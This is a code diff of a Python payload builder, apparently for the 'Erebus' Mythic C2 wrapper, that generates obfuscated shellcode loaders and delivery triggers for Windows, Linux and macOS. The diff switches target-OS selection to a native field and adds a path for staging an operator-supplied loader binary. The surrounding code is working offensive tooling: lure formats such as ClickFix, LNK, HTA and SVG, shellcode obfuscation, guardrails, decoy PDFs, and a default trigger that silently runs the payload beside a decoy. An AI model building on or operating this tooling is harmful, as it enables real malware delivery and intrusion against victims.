-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -1513,10 +1496,10 @@ NOTE: Loaders are written in C++ - Supplied shellcode format must be raw for `Lo
             choices = ["0", "1", "2", "3"],
             default_value = "1",
             required = False,
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
                 HideCondition(name="0.1 Loader Type", operand=HideConditionOperand.EQ, value="ClickOnce"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -1570,10 +1553,10 @@ appdomain (self)""",
             choices=["LNK", "BAT", "MSI", "MSC", "HTML", "ClickFix", "HTA", "URL", "JS", "CHM", "SVG", "HTML-Encrypted", "HTML-Geofenced", "SearchMS", "UDL", "QR", "AppDomain", "VSCode", "OneNote", "CMSTP", "Regsvr32", "XSL", "InstallUtil"],
             default_value="BAT",
             required=False,
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
                 HideCondition(name="0.8 Output Extension Source", operand=HideConditionOperand.NotEQ, value="Trigger"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -1585,9 +1568,7 @@ appdomain (self)""",
             choices=["Bash", "Desktop", "HTML", "QR"],
             default_value="Bash",
             required=False,
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Linux"),
-            ],
+            supported_os=[SupportedOS.Linux],
         ),
 
         BuildParameter(
@@ -1598,9 +1579,7 @@ appdomain (self)""",
             choices=["Command", "AppleScript", "PKG", "AppBundle", "AppBundle-AdHoc", "DMG", "HTML", "QR"],
             default_value="Command",
             required=False,
-            hide_conditions=[
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="macOS"),
-            ],
+            supported_os=[SupportedOS.MacOS],
         ),
 
         BuildParameter(
@@ -1609,6 +1588,7 @@ appdomain (self)""",
             parameter_type = BuildParameterType.String,
             description = "Choose a command to run when the trigger is executed.",
             default_value = "C:\\Windows\\System32\\conhost.exe",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
                 HideCondition(name="0.8 Output Extension Source", operand=HideConditionOperand.NotEQ, value="Trigger"),
@@ -1619,7 +1599,6 @@ appdomain (self)""",
                 HideCondition(name="0.9 Trigger Type", operand=HideConditionOperand.EQ, value="ClickFix"),
                 HideCondition(name="0.9 Trigger Type", operand=HideConditionOperand.EQ, value="URL"),
                 HideCondition(name="0.9 Trigger Type", operand=HideConditionOperand.EQ, value="VSCode"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -1629,6 +1608,7 @@ appdomain (self)""",
             parameter_type = BuildParameterType.String,
             description = "Choose a command to run when the trigger is executed.",
             default_value = "--headless cmd.exe /Q /c erebus.exe | decoy.pdf",
+            supported_os=[SupportedOS.Windows],
             hide_conditions = [
                 HideCondition(name="0.0 Main Payload Type", operand=HideConditionOperand.NotEQ, value="Loader"),
                 HideCondition(name="0.8 Output Extension Source", operand=HideConditionOperand.NotEQ, value="Trigger"),
@@ -1639,7 +1619,6 @@ appdomain (self)""",
                 HideCondition(name="0.9 Trigger Type", operand=HideConditionOperand.EQ, value="ClickFix"),
                 HideCondition(name="0.9 Trigger Type", operand=HideConditionOperand.EQ, value="URL"),
                 HideCondition(name="0.9 Trigger Type", operand=HideConditionOperand.EQ, value="VSCode"),
-                HideCondition(name="0.0 Target OS", operand=HideConditionOperand.NotEQ, value="Windows"),
             ]
         ),
 
@@ -4350,7 +4329,7 @@ generated if none have been entered.""",
         return None
 
     def _resolve_build_metadata(self):
-        _target_os = self.get_parameter("0.0 Target OS")
+        _target_os = self.selected_os
         _main_type = self.get_parameter("0.0 Main Payload Type")
 
         _arch_map = {
@@ -4387,7 +4366,7 @@ generated if none have been entered.""",
             raw_arch = self.get_parameter("0.2a-L Linux Architecture") or "x86_64"
             lnx_type = self.get_parameter("0.1-L Linux Loader Type") or "ELF"
             raw_fmt = "so" if lnx_type == "Shared Object" else "elf"
-        elif _target_os == "macOS":
+        elif _target_os == "MacOS":
             raw_arch = self.get_parameter("0.2a-M macOS Architecture") or "x86_64"
             mac_type = self.get_parameter("0.1-M macOS Loader Type") or "MachO"
             raw_fmt = "dylib" if mac_type == "Dylib" else "macho"
@@ -4420,6 +4399,12 @@ generated if none have been entered.""",
                     preflight_errors.append(tool)
             if preflight_errors:
                 response.build_stderr = f"Missing build tools: {', '.join(preflight_errors)}. Check Dockerfile."
+                return response
+
+            # v4 native OS selection: the build message must carry selected_os
+            if not self.selected_os:
+                response.build_message = "selected_os missing from build message"
+                response.build_stderr = "selected_os missing from build message"
                 return response
 
             # Initialize IOCs tracking list
@@ -4570,6 +4555,54 @@ generated if none have been entered.""",
                 output += f"[+] {donut_msg}\n"
                 await self._build_step("[T1027] - Donut Conversion", donut_msg, success=True)
 
+            ######################### Provided Loader Section #########################
+            # 0.1b Loader Source = "Provided Loader": stage an operator-supplied,
+            # pre-built loader PE (e.g. from a CI pipeline such as Daedalus) in
+            # place of the compiled Erebus.Loaders shellcode loader. The bytes are
+            # written straight to payload/erebus.<0.2 Loader Format>; the shellcrypt
+            # obfuscation block below AND the Erebus loader compile further down are
+            # both skipped. Everything downstream (codesign, triggers, containers,
+            # decoys, persistence, 0.0g all-variants) consumes payload/ unchanged.
+            # The Mythic-wrapped shellcode payload is still required
+            # (wrapper_payload_requirements) - it is the shellcode the provided
+            # loader embeds.
+            provided_loader = (
+                self.get_parameter("0.0 Main Payload Type") == "Loader"
+                and self.get_parameter("0.1 Loader Type") == "Shellcode Loader"
+                and self.get_parameter("0.1b Loader Source") == "Provided Loader"
+            )
+            if provided_loader:
+                _pl_file_id = self.get_parameter("0.1c Provided Loader File")
+                if not _pl_file_id:
+                    await self._fail_step(response, "[T1027] - Provided Loader",
+                        "'0.1b Loader Source' is 'Provided Loader' but '0.1c Provided Loader File' is empty - upload a pre-built loader PE.",
+                        "Provided Loader selected but no loader file uploaded (0.1c Provided Loader File is empty).")
+                    return response
+
+                _pl_resp = await SendMythicRPCFileGetContent(
+                    MythicRPCFileGetContentMessage(AgentFileId=_pl_file_id)
+                )
+                if not _pl_resp.Success or not _pl_resp.Content:
+                    await self._fail_step(response, "[T1027] - Provided Loader",
+                        "Failed to retrieve the provided loader file from Mythic.",
+                        "Failed to retrieve provided loader file (0.1c Provided Loader File).")
+                    return response
+
+                _pl_bytes = _pl_resp.Content
+                if _pl_bytes[:2] != b"\x4d\x5a":
+                    await self._fail_step(response, "[T1027] - Provided Loader",
+                        "The provided loader file is not a PE - no leading MZ (0x4D 0x5A) header found. '0.1c Provided Loader File' must be a pre-built PE binary.",
+                        "Provided loader rejected: no leading MZ header (expected a PE binary).")
+                    return response
+
+                _pl_format = self.get_parameter("0.2 Loader Format") or "exe"
+                _pl_dest = payload_dir / f"erebus.{_pl_format}"
+                _pl_dest.write_bytes(_pl_bytes)
+                await self._build_step("[T1027] - Provided Loader",
+                    f"Using provided loader binary ({len(_pl_bytes)} bytes), skipping Erebus loader compile",
+                    success=True)
+            ######################### End of Provided Loader Section #########################
+
             ######################### Shellcode Obfuscation Section #########################
             # Defaults for config template rendering (may be updated after shellcrypt output)
             encryption_type_map = {
@@ -4617,7 +4650,7 @@ generated if none have been entered.""",
                 encryption_key=_key,
             )
 
-            if not mz_pe_mode:
+            if not mz_pe_mode and not provided_loader:
                 process = await asyncio.create_subprocess_exec(
                     *cmd,
                     stdout=asyncio.subprocess.PIPE,
@@ -4685,7 +4718,7 @@ generated if none have been entered.""",
                 elif self.get_parameter("0.0 Main Payload Type") == "Hijack":
                     shutil.copy(src=str(obfuscated_shellcode_path),
                                 dst=str(encrypted_shellcode_path_sc))
-                elif self.get_parameter("0.0 Target OS") == "Linux":
+                elif self.selected_os == "Linux":
                     # Write raw shellcode bytes as a C array into the NixLoader header.
                     # The Linux loader embeds shellcode directly without a Win32 decrypt
                     # pipeline - obfuscation is applied at the trigger/delivery layer.
@@ -4699,7 +4732,7 @@ generated if none have been entered.""",
                             f"static unsigned char shellcode[] = {{ {_hex} }};\n"
                         )
                     output += f"[DEBUG] Wrote {len(_raw)} raw bytes to {nix_shellcode_h}\n"
-                elif self.get_parameter("0.0 Target OS") == "macOS":
+                elif self.selected_os == "MacOS":
                     with open(str(mythic_shellcode_path), "rb") as _f:
                         _raw = _f.read()
                     _hex = ", ".join(f"0x{b:02X}" for b in _raw)
@@ -4746,14 +4779,14 @@ generated if none have been entered.""",
                     response.build_message = "Shellcode Generated!"
                     await self._build_step("[T1027] - Shellcode Obfuscation", "Obfuscated Shellcode - Continuing to Next Step", success=True)
 
-            elif not mz_pe_mode and process.returncode != 0:
+            elif not mz_pe_mode and not provided_loader and process.returncode != 0:
                 response.payload = b""
                 await self._build_step("[T1027] - Shellcode Obfuscation", "Failed to obfuscate shellcode", success=False)
                 response.build_message = "Failed to obfuscate shellcode."
                 response.build_stderr = output + "\n" + obfuscated_shellcode_path
                 return response
 
-            elif not mz_pe_mode:
+            elif not mz_pe_mode and not provided_loader:
                 response.payload = b""
                 response.status = BuildStatus.Error
                 await self._build_step("[T1027] - Shellcode Obfuscation", "Failed to obfuscate shellcode", success=False)
@@ -4770,11 +4803,11 @@ generated if none have been entered.""",
 
             # Override payload_type for non-Windows targets so the Linux/macOS
             # compilation path is taken instead of the Windows Loader/Hijack path.
-            _target_os = self.get_parameter("0.0 Target OS")
+            _target_os = self.selected_os
             if _target_os == "Linux":
                 payload_type = "Linux"
-            elif _target_os == "macOS":
-                payload_type = "macOS"
+            elif _target_os == "MacOS":
+                payload_type = "MacOS"
 
             print(f'User Selected: {payload_type} (Target OS: {_target_os})')
 
@@ -4833,7 +4866,9 @@ generated if none have been entered.""",
             elif payload_type == "Loader":
                 loader_type = self.get_parameter("0.1 Loader Type")
 
-                if loader_type == "Shellcode Loader":
+                # Provided Loader: nothing to compile, so no config.hpp to render
+                # (and no obfuscated shellcode file to copy into the loader tree).
+                if loader_type == "Shellcode Loader" and not provided_loader:
                     shutil.copy(dst=f"{shellcode_loader_path}/erebus.bin",
                                 src=obfuscated_shellcode_path)
 
@@ -5161,7 +5196,9 @@ generated if none have been entered.""",
             elif payload_type == "Loader":
                 loader_type = self.get_parameter("0.1 Loader Type")
 
-                if loader_type == "Shellcode Loader":
+                # Provided Loader: skip the compile prep (guardrail.hpp render,
+                # make cmd construction) - no Erebus loader is compiled.
+                if loader_type == "Shellcode Loader" and not provided_loader:
                     # Configure guardrails for Shellcode Loader
                     guardrail_template = environment.get_template("guardrail.hpp")
                     guardrails_enabled = self.get_parameter("0.5a Enable Guardrails")
@@ -5455,7 +5492,7 @@ generated if none have been entered.""",
                 payload_output_file = f"{nix_loader_path}/erebus_nix{_lnx_out_ext}"
                 payload_final_name  = f"erebus_nix{_lnx_out_ext}"
 
-            elif payload_type == "macOS":
+            elif payload_type == "MacOS":
                 _mac_fmt   = {"MachO": "macho", "Dylib": "dylib"}.get(
                     self.get_parameter("0.1-M macOS Loader Type"), "macho")
                 _mac_arch  = self.get_parameter("0.2a-M macOS Architecture") or "x86_64"
@@ -5503,7 +5540,21 @@ generated if none have been entered.""",
                 payload_final_name  = f"erebus_mac{_mac_out_ext}"
 
             # Execute compilation
-            if mz_pe_mode:
+            # Provided Loader: the operator-supplied binary was already staged
+            # into payload/erebus.<format> in the Provided Loader Section above -
+            # skip the Erebus loader compile entirely. Takes precedence over
+            # mz_pe_mode so a PE shellcode cannot overwrite the staged loader.
+            if provided_loader:
+                loader_format = self.get_parameter("0.2 Loader Format") or "exe"
+                payload_path = str(payload_dir / f"erebus.{loader_format}")
+                response.status = BuildStatus.Success
+                response.build_message = "Provided loader staged - skipping Erebus loader compilation"
+                await self._build_step(
+                    "[T1027] - Provided Loader",
+                    f"Provided loader binary in place at {payload_path} ({os.path.getsize(payload_path)} bytes) - skipping Erebus loader compile",
+                    success=True,
+                )
+            elif mz_pe_mode:
                 # MZ header detected upstream - PE supplied directly, skip compilation.
                 loader_format = self.get_parameter("0.2 Loader Format") or "exe"
                 _pd = Path(agent_build_path) / "payload"
@@ -5766,7 +5817,7 @@ generated if none have been entered.""",
                             await self._build_step(compile_step_name, "Failed to Compile VM Loader", success=False)
                             return response
 
-                elif payload_type in ("Linux", "macOS"):
+                elif payload_type in ("Linux", "MacOS"):
                     payload_path = PurePath(agent_build_path) / "payload" / payload_final_name
                     payload_path = str(payload_path)
 
@@ -6385,10 +6436,10 @@ generated if none have been entered.""",
                 decoy_dir = Path(agent_build_path) / "decoys"
                 decoy_file = decoy_dir / "decoy.pdf"
 
-                target_os = self.get_parameter("0.0 Target OS")
+                target_os = self.selected_os
                 if target_os == "Linux":
                     trigger_type = self.get_parameter("0.9-L Linux Trigger Type")
-                elif target_os == "macOS":
+                elif target_os == "MacOS":
                     trigger_type = self.get_parameter("0.9-M macOS Trigger Type")
                 else:
                     trigger_type = self.get_parameter("0.9 Trigger Type")
